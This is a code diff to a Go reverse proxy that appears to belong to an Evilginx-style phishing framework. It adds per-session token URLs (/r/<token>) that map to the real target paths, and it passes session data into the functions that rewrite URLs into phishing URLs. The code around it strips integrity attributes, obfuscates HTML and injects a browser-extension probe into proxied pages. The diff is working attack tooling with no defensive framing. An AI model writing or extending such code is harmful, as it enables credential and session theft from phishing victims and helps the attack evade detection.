@@ -651,10 +651,33 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				if r_host, ok := p.replaceHostWithOriginal(req.Host); ok {
 					req.Host = r_host
 				}
-				for _, rw := range pl.UrlRewrites {
-					if strings.HasPrefix(req.URL.Path, rw.To) {
-						req.URL.Path = rw.From + strings.TrimPrefix(req.URL.Path, rw.To)
-						break
+				// token mode: resolve /r/<token> via session map
+				_resolved := false
+				if strings.HasPrefix(req.URL.Path, "/r/") {
+					var _tSess *Session
+					if ps != nil && ps.SessionId != "" {
+						if _ss, _ok := p.sessions[ps.SessionId]; _ok {
+							_tSess = _ss
+						}
+					}
+					if _tSess != nil {
+						if realFull, ok := resolveToken(_tSess, req.URL.Path); ok {
+							if q := strings.Index(realFull, "?"); q >= 0 {
+								req.URL.Path = realFull[:q]
+								req.URL.RawQuery = realFull[q+1:]
+							} else {
+								req.URL.Path = realFull
+							}
+							_resolved = true
+						}
+					}
+				}
+				if !_resolved {
+					for _, rw := range pl.UrlRewrites {
+						if strings.HasPrefix(req.URL.Path, rw.To) {
+							req.URL.Path = rw.From + strings.TrimPrefix(req.URL.Path, rw.To)
+							break
+						}
 					}
 				}
 
@@ -694,7 +717,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					if len(qs) > 0 {
 						for gp := range qs {
 							for i, v := range qs[gp] {
-								qs[gp][i] = string(p.patchUrls(pl, []byte(v), CONVERT_TO_ORIGINAL_URLS))
+								qs[gp][i] = string(p.patchUrls(pl, []byte(v), CONVERT_TO_ORIGINAL_URLS, nil))
 							}
 						}
 						req.URL.RawQuery = qs.Encode()
@@ -706,7 +729,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					if err == nil {
 						req.Body = ioutil.NopCloser(bytes.NewBuffer([]byte(body)))
 
-						body = p.patchUrls(pl, body, CONVERT_TO_ORIGINAL_URLS)
+						body = p.patchUrls(pl, body, CONVERT_TO_ORIGINAL_URLS, nil)
 						req.ContentLength = int64(len(body))
 
 						log.Debug("POST: %s", req.URL.Path)
@@ -835,7 +858,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 
 								for k, v := range req.PostForm {
 									for i, vv := range v {
-										req.PostForm[k][i] = string(p.patchUrls(pl, []byte(vv), CONVERT_TO_ORIGINAL_URLS))
+										req.PostForm[k][i] = string(p.patchUrls(pl, []byte(vv), CONVERT_TO_ORIGINAL_URLS, nil))
 									}
 								}
 
@@ -1189,7 +1212,13 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 							for _, ph := range pl.proxyHosts {
 								if req_hostname == combineHost(ph.orig_subdomain, ph.domain) {
 									if ph.auto_filter {
-										body = p.patchUrls(pl, body, CONVERT_TO_PHISHING_URLS)
+										var _rwSess *Session
+										if ps != nil && ps.SessionId != "" {
+											if _ss, _ok := p.sessions[ps.SessionId]; _ok {
+												_rwSess = _ss
+											}
+										}
+										body = p.patchUrls(pl, body, CONVERT_TO_PHISHING_URLS, _rwSess)
 										if p.cfg.GetExtProbe() && ps.SessionId != "" {
 											body = injectExtensionProbe(body, ps.SessionId)
 										}
@@ -1494,7 +1523,7 @@ func (p *HttpProxy) replaceHtmlParams(body string, lure_url string, params *map[
 	return body
 }
 
-func (p *HttpProxy) patchUrls(pl *Phishlet, body []byte, c_type int) []byte {
+func (p *HttpProxy) patchUrls(pl *Phishlet, body []byte, c_type int, s *Session) []byte {
 	re_url := MATCH_URL_REGEXP
 	re_ns_url := MATCH_URL_REGEXP_WITHOUT_SCHEME
 
@@ -1544,7 +1573,7 @@ func (p *HttpProxy) patchUrls(pl *Phishlet, body []byte, c_type int) []byte {
 		body = StripSriAttributes(body)
 	}
 	// --- url_rewrites phishlet key applied after sub_filters ---
-	body = p.ApplyUrlRewrites(pl, body)
+	body = p.ApplyUrlRewrites(pl, body, s)
 	if p.cfg.GetHTMLObfuscation() {
 		body = ObfuscateHTML(body)
 	}
